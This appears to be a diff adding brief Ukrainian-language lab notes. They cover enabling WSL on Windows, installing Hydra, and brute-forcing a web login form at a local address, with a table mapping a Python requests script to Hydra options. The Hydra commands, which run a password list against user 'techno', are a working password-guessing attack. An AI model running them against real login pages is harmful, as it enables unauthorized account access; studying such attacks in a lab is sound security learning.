@@ -1,0 +1,25 @@
+wsl --install
+wsl 
+
+Увімкніть підсистему Windows для Linux
+dism.exe /online /enable-feature /featurename:Microsoft-Windows-Subsystem-Linux /all /norestart
+
+Увімкніть платформу віртуальної машини
+dism.exe /online /enable-feature /featurename:VirtualMachinePlatform /all /norestart
+
+hydra -l ЛОГІН -P ФАЙЛ_ПАРОЛІВ АДРЕСА http-post-form "ШЛЯХ:ПОЛЯ_ФОРМИ:F=ПОВІДОМЛЕННЯ_ПРО_ПОМИЛКУ"
+
+sudo apt update
+sudo apt install hydra
+
+hydra -h
+
+hydra -I -V -l techno -P passwords.txt "http-post-form://192.168.0.101:5000/autorisation:username=^USER^&password=^PASS^:F=username"
+
+Python requests	Hydra
+username = "techno"	-l techno
+passwords.txt	-P passwords.txt
+http://192.168.0.107:5000	Адреса сервера
+/autorisation	Шлях форми
+data з username, password	Поля POST-форми
+Перевірка r.url.endswith("/")	Ознака успішної авторизації
